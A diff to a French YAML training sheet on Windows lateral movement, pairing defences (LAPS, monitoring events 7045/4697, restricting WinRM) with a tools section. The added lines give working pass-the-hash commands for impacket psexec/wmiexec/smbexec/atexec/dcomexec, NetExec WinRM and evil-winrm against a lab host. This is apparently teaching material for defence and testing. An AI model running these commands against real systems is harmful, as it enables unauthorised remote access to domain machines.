@@ -30,6 +30,6 @@ sections:
       - "**Parade** : LAPS (un mot de passe local par machine), surveillance `7045`/`4697`, restreindre WinRM."
   - titre: Outils
     points:
-      - "`impacket-psexec -hashes :<hash> domaine/administrateur srv01.domaine.lab`"
-      - "`impacket-wmiexec`, `impacket-atexec`, `impacket-dcomexec`"
-      - "`crackmapexec winrm srv01.domaine.lab -u administrateur -H <hash> -x whoami`"
+      - "`impacket-psexec -hashes :<hash> domaine/administrateur@10.0.0.11` — la cible fait partie de la chaîne d'identité (`domaine/utilisateur:motdepasse@cible`) ; PSEXEC dépose un service, bruyant (7045)."
+      - "`impacket-wmiexec` et `impacket-smbexec` (shells semi-interactives, plus discrètes), `impacket-atexec` et `impacket-dcomexec` — même chaîne `domaine/utilisateur:motdepasse@10.0.0.11` ; `atexec` prend la commande en dernier argument."
+      - "`nxc winrm 10.0.0.11 -u administrateur -H <hash> -X whoami` (NetExec, successeur de CrackMapExec : `-X` = PowerShell, `-x` = cmd) ; `evil-winrm -i 10.0.0.11 -u administrateur -H <hash>` pour un shell complet."
